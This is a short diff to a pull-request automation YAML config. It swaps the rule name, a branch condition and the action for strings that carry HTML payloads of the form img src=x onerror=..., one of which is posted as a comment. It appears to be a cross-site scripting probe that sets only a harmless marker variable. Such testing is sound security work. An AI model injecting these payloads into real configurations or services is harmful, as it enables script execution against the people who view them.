@@ -1,8 +1,7 @@
----
 pull_request_rules:
-  - name: default
+  - name: "mhgx22676-RULE<img src=x onerror=window.__mhgx22676RULE=1>"
     conditions:
-      - base-branch=main
+      - "base-branch=<img src=x onerror=window.__mhgx22676COND=1>"
     actions:
-      queue:
-        name: default
+      comment:
+        message: "mhgx22676-COMMENT<img src=x onerror=window.__mhgx22676COM=1>"
